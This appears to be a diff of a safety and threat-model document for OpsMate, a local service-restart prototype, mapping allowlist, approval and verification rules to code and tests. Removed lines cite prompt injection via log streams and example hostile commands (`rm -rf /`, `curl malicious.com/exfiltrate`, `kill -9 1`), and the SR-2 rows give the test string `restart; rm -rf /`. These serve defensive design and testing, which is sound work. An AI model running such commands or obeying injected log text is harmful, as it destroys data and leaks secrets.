@@ -1,72 +1,73 @@
-# OpsMate: Safety Architecture & Threat Model
+# OpsMate: Safety Model & Rules
 
-> **Fundamental Principle:** The LLM proposes; a deterministic policy engine decides. The LLM never has shell access and never executes arbitrary commands.
+> **Core Principle:** A rule-based detector proposes an action; a deterministic policy engine decides whether it may run. Nothing executes arbitrary shell commands.
+
+OpsMate is a local prototype intended for demonstration on `127.0.0.1`. It has no authentication on the API or dashboard and is not designed for public exposure.
 
 ---
 
 ## 1. Threat Model
 
-In an autonomous operations (AIOps) system, the primary risks arise from:
-1. **Prompt Injection & Hallucination:** An LLM or external log stream attempting to trick the agent into running unauthorized commands (e.g. `rm -rf /`, `curl malicious.com/exfiltrate`, `kill -9 1`).
-2. **Process Hijacking / Unintended Process Destruction:** A remediation script killing the wrong process because an OS PID was recycled or a process argument was spoofed.
-3. **Flapping & Execution Storms:** A remediation loop endlessly restarting a broken service or creating thousands of duplicate incidents.
-4. **False Positive Resolution:** Marking an incident resolved when the system is still failing, blinding on-call engineers.
-5. **Unauthorized Actions:** An automated system acting without human sign-off on sensitive production changes.
+The safety controls address these risks for a local automated-remediation prototype:
+
+1. **Unsafe Action or Injection Strings:** Unexpected action IDs, target names, or shell metacharacters reaching execution.
+2. **Signaling the Wrong Process:** A recycled PID causing `SIGTERM`/`SIGKILL` to hit an unrelated process.
+3. **Flapping & Duplicate Actions:** Opening repeated incidents for one outage or running multiple restarts for the same incident.
+4. **False-Positive Resolution:** Marking an incident `RESOLVED` even though the service is still unhealthy after restart.
+5. **Unapproved or Interrupted Execution:** Running a restart without human sign-off, or silently re-running a restart after OpsMate itself restarts.
 
 ---
 
-## 2. Safety Rules and Implementation Controls
+## 2. Safety Rules, Enforcement, and Test Coverage
 
-| Rule # | Requirement | How It Is Enforced in Code | How It Is Tested |
+| Rule # | Requirement | How It Is Enforced in Code | Automated Test Coverage |
 | :--- | :--- | :--- | :--- |
-| **SR-1** | **No Arbitrary Shell Execution** | `subprocess.run(..., shell=True)` and `eval()`/`exec()` are strictly banned across the codebase. Process spawning must use explicit argument lists: `[sys.executable, "-m", "opsmate.demo_service", ...]`. | Unit tests verify process spawn arguments; static analysis / lint check for `shell=True`. |
-| **SR-2** | **Allowlist-Only Actions** | The `ActionRegistry` defines a finite, hardcoded dictionary of permitted actions (`restart_demo_service`). Any action ID not present in this dictionary is rejected immediately by the Policy Engine. | `test_policy_rejects_unknown_action` tests random strings and shell injections like `restart; rm -rf /`. |
-| **SR-3** | **Strict Target Validation** | Actions cannot target arbitrary hosts, URLs, or paths. The target parameter must strictly match the configured demo service identifier (`demo_service`). | `test_policy_rejects_invalid_target` verifies rejection when target is modified to `system_db` or `/etc/hosts`. |
-| **SR-4** | **Verified Process Ownership** | Before sending any signal (`SIGTERM`, `SIGKILL`), OpsMate checks `psutil.Process(pid)`. It asserts: (1) `proc.is_running()`, (2) `proc.cmdline()` contains `opsmate.demo_service`, (3) Process UID (`proc.uids().real`) matches the current user (`os.getuid()`) on POSIX (or `proc.username()` fallback), failing closed if metadata is inaccessible. | `tests/test_process_ownership.py` verifies valid owner, wrong cmdline, different UID, dead process, inaccessible metadata, and refusal to signal. |
-| **SR-5** | **Mandatory Human Approval** | The Policy Engine enforces `incident.state == IncidentState.APPROVED` and checks that `approved_by` is populated. No execution can be initiated directly from `OPEN` or `ACTION_PROPOSED`. | `test_policy_blocks_unapproved_execution` verifies denial when incident is in `ACTION_PROPOSED` or `OPEN`. |
-| **SR-6** | **Single Remediation Guard** | At most one remediation action can be executed per incident. Once an action enters `EXECUTING`, subsequent execution attempts on that incident are denied. | `test_policy_prevents_duplicate_execution_per_incident`. |
-| **SR-7** | **Zero Execution Concurrency** | OpsMate enforces a global execution lock: no two remediation actions can execute simultaneously. | `test_executor_rejects_concurrent_execution`. |
-| **SR-8** | **Untrusted Output Handling** | Logs, error strings, and HTTP response bodies are treated as untrusted strings. They are stored in JSON database fields and never parsed as code or shell commands. | `test_error_details_escaped_in_audit_and_incident`. |
-| **SR-9** | **Mandatory Post-Verification** | An incident can NEVER transition directly from `EXECUTING` to `RESOLVED`. It must transition to `VERIFYING`, where the health check is polled multiple times. If verification fails, it transitions to `FAILED` or `ESCALATED`. | `test_failed_verification_marks_incident_failed_not_resolved`. |
-| **SR-10**| **Immutable Audit Trail** | Every proposal, human approval, policy evaluation (allow/deny), execution start/finish, and verification probe is written to an append-only `audit_log` table. | `test_audit_trail_sequence_completeness`. |
+| **SR-1** | **No Arbitrary Shell Execution** | `opsmate/actions/restart.py` spawns processes with an explicit list (`[sys.executable, "-m", "opsmate.demo_service", ...]`) and default `shell=False`. No `shell=True`, `eval()`, or `exec()` is used in the codebase. | **Not covered by an automated test.** (No test inspects subprocess arguments or statically scans for `shell=True`.) |
+| **SR-2** | **Allowlist-Only Actions** | `ACTION_REGISTRY` in `opsmate/actions/registry.py` contains only `restart_demo_service`. `PolicyEngine.evaluate()` checks `is_safe_identifier()` and `is_action_allowed()`. | `tests/test_policy.py::test_policy_denies_unknown_action`, `tests/test_policy.py::test_policy_denies_shell_injection_strings`. |
+| **SR-3** | **Strict Target Validation** | `PolicyEngine.evaluate()` requires `action.target == self.allowed_target` (`demo_service`) after `is_safe_identifier()`. `restart_demo_service()` also rejects mismatched targets with `ValueError`. | `tests/test_policy.py::test_policy_denies_wrong_target`, `tests/test_policy.py::test_policy_denies_shell_injection_strings`. |
+| **SR-4** | **Verified Process Ownership (and Zombie Handling)** | Before signaling a live PID, `stop_demo_service()` calls `is_demo_service_process(proc)`, checking `proc.is_running()`, `"opsmate.demo_service"` in `proc.cmdline()`, and `proc.uids().real == os.getuid()` on POSIX (or non-empty `proc.username()` fallback), failing closed on metadata errors and raising `RuntimeError("SAFETY ABORT: ...")`. Zombies (`STATUS_ZOMBIE` / `ZombieProcess`) are treated as already dead: no signal is sent and the PID file is removed. | `tests/test_process_ownership.py` (`test_is_demo_service_process_valid_current_user`, `test_is_demo_service_process_incorrect_cmdline`, `test_is_demo_service_process_different_owner`, `test_is_demo_service_process_not_running`, `test_is_demo_service_process_inaccessible_metadata`, `test_stop_demo_service_refuses_to_signal_unverified_process`) and `tests/test_integration.py::test_second_crash_can_be_recovered`. |
+| **SR-5** | **Explicit Human Approval** | `PolicyEngine.evaluate()` requires `incident.state == IncidentState.APPROVED` and a non-empty `incident.approved_by`. The API only accepts approval in `ACTION_PROPOSED`. Note: the API does not authenticate callers. | `tests/test_policy.py::test_policy_denies_unapproved_state`, `tests/test_policy.py::test_policy_denies_missing_human_approver`, `tests/test_api.py::test_api_reject_flow`. |
+| **SR-6** | **Single Remediation Per Incident** | `PolicyEngine.evaluate()` denies execution if `incident.execution_result is not None`. The API returns HTTP 409 when approving an incident not in `ACTION_PROPOSED`. | `tests/test_policy.py::test_policy_denies_second_execution`, `tests/test_api.py::test_api_approve_twice_returns_409`. |
+| **SR-7** | **Single-Process Execution Lock** | `ActionExecutor.execute_and_verify()` acquires the module-level `threading.Lock` (`_EXECUTION_LOCK`) non-blockingly and raises `ExecutionError` if already held. `PolicyEngine.evaluate(..., check_lock=True)` also checks `_EXECUTION_LOCK.locked()`. This lock only protects within a single OpsMate process. | **Not covered by an automated test.** (No test asserts concurrent execution is rejected while `_EXECUTION_LOCK` is held.) |
+| **SR-8** | **Untrusted Output Handling** | Error strings and probe outputs are stored as JSON strings in SQLite and never passed to a shell or evaluated as code. The dashboard renders values through `escapeHtml()`. | **Not covered by an automated test.** (No test exercises escaping of untrusted error strings in audit logs or HTML.) |
+| **SR-9** | **Mandatory Post-Action Verification** | `ALLOWED_TRANSITIONS` prevents moving directly from `EXECUTING` to `RESOLVED`. `ActionExecutor` sleeps for `restart_grace_period_seconds` (default 1.5s) and polls `/health` up to `verify_retries` (default 4) times. The first HTTP 200 marks `RESOLVED`; otherwise it marks `FAILED` without auto-retry. | `tests/test_state_machine.py::test_invalid_transitions_raise`, `tests/test_executor.py::test_executor_failure_path_marks_failed_never_resolved`, `tests/test_executor.py::test_executor_action_crash_marks_failed`, `tests/test_failed_recovery.py::test_persistent_failure_recovery_fails_verification`. |
+| **SR-10** | **Append-Only Audit Log (Application Code)** | `IncidentRepository` only provides `append_audit_log()` and `get_audit_trail()`; it has no update or delete methods for `audit_log`. There are no SQLite triggers or cryptographic checks protecting rows from direct database modification. | Presence of key events is checked in `tests/test_executor.py::test_executor_success_path_marks_resolved`, `tests/test_executor.py::test_executor_failure_path_marks_failed_never_resolved`, `tests/test_failed_recovery.py::test_persistent_failure_recovery_fails_verification`, `tests/test_integration.py::test_full_lifecycle_real_subprocess`, `tests/test_api.py::test_api_approve_success_flow`, `tests/test_api.py::test_api_reject_flow`, and `tests/test_api.py::test_startup_marks_interrupted_incidents_failed_and_leaves_proposed`. **Append-only enforcement at the DB level is not implemented or tested.** |
+| **SR-11** | **No Auto-Retry of Interrupted Incidents** | On API startup (before the monitor starts), `recover_interrupted_incidents()` transitions `APPROVED`, `EXECUTING`, and `VERIFYING` incidents to `FAILED` with an `INCIDENT_INTERRUPTED` audit entry. It never re-runs the restart. | `tests/test_api.py::test_startup_marks_interrupted_incidents_failed_and_leaves_proposed`. |
+| **SR-12** | **One Incident Per Outage** | `IncidentDetector` suppresses repeat incidents after `FAILED` or `REJECTED` in the same outage until a healthy probe arrives. After `RESOLVED`, the next failed probe resets the failure streak to `1`, requiring `threshold` (default 3) new failures. | `tests/test_detection.py::test_no_incident_below_threshold`, `tests/test_detection.py::test_no_duplicate_incident_for_ongoing_failure`, `tests/test_detection.py::test_no_repeat_incident_after_failed_in_same_outage`, `tests/test_detection.py::test_no_repeat_incident_after_rejected_in_same_outage`, `tests/test_detection.py::test_new_outage_after_healthy_probe_opens_incident`, `tests/test_detection.py::test_new_failure_after_resolved_requires_three_new_failures`. |
 
 ---
 
-## 3. The Allowlisted Action Design
+## 3. Allowlisted Action Model
 
-The system does NOT accept shell scripts or command-line strings as input from users, LLMs, or configuration files.
-
-Instead, remediation actions are represented as structured typed models:
+Proposals are typed Pydantic models (`opsmate/models.py`):
 
 ```python
 class ProposedAction(BaseModel):
-    action_id: str  # Must match ActionRegistry key (e.g. "restart_demo_service")
-    target: str     # Must match allowed targets (e.g. "demo_service")
-    reason: str     # Human-readable justification
-    parameters: dict = Field(default_factory=dict)
+    action_id: str
+    target: str
+    reason: str
+    parameters: Dict[str, Any] = Field(default_factory=dict)
 ```
 
-### Deterministic Policy Evaluation:
+`PolicyEngine.evaluate()` evaluates these rules in order:
+
 ```text
-IF proposed_action.action_id NOT IN ActionRegistry:
-    DENY("Unknown action ID")
-IF proposed_action.target != "demo_service":
-    DENY("Target not permitted")
-IF incident.state != "APPROVED":
-    DENY("Human approval required before execution")
-IF incident.execution_result IS NOT NULL:
-    DENY("Action already executed for this incident")
-IF another_action_is_running():
-    DENY("Concurrent execution lock active")
-
-ALLOW("All safety invariants satisfied")
+1. proposal exists                              -> RULE_PROPOSAL_REQUIRED
+2. action_id and target match ^[a-zA-Z0-9_\-]+$ -> RULE_SAFE_IDENTIFIER (length 1..100)
+3. action_id in ACTION_REGISTRY                 -> RULE_ALLOWLIST_CHECK
+4. target == allowed_target ("demo_service")    -> RULE_TARGET_VALIDATION
+5. incident.state == APPROVED                   -> RULE_APPROVAL_STATE_REQUIRED
+6. incident.approved_by is non-empty            -> RULE_HUMAN_APPROVER_REQUIRED
+7. incident.execution_result is None            -> RULE_SINGLE_REMEDIATION_PER_INCIDENT
+8. lock not held (when check_lock=True)         -> RULE_CONCURRENCY_LOCK
 ```
+
+Note that `ActionExecutor.execute_and_verify()` passes `check_lock=False` to `evaluate()` and then acquires `_EXECUTION_LOCK` itself via `acquire(blocking=False)`, raising `ExecutionError` if another action is running.
 
 ---
 
-## 4. Sandbox and Isolation Boundaries
+## 4. Local Isolation Boundaries
 
-- **Localhost Only:** The demo service and OpsMate bind exclusively to `127.0.0.1`.
-- **Filesystem Confinement:** OpsMate only reads and writes to its local `data/` directory (`data/opsmate.db`, `data/demo_service.pid`).
-- **No System Services:** OpsMate does not interact with `launchd`, `systemd`, `cron`, or root-level daemons.
-- **No Privileged Execution:** Never requires or runs with `sudo`.
+- **Localhost binding:** `demo_service.py` enforces `--host` in `("127.0.0.1", "localhost")`. `scripts/start.sh` and `opsmate/config.py` default both services to `127.0.0.1` (`api.py` itself does not enforce the host flag if started manually with another `--host`).
+- **Workspace paths:** Runtime files live in `data/` (`opsmate.db`, `demo_service.pid`, `opsmate_api.pid`, `demo_service_fault.flag`) and `logs/`. All are gitignored.
+- **No system services or privileges:** OpsMate never interacts with `launchd`, `systemd`, or `sudo`.
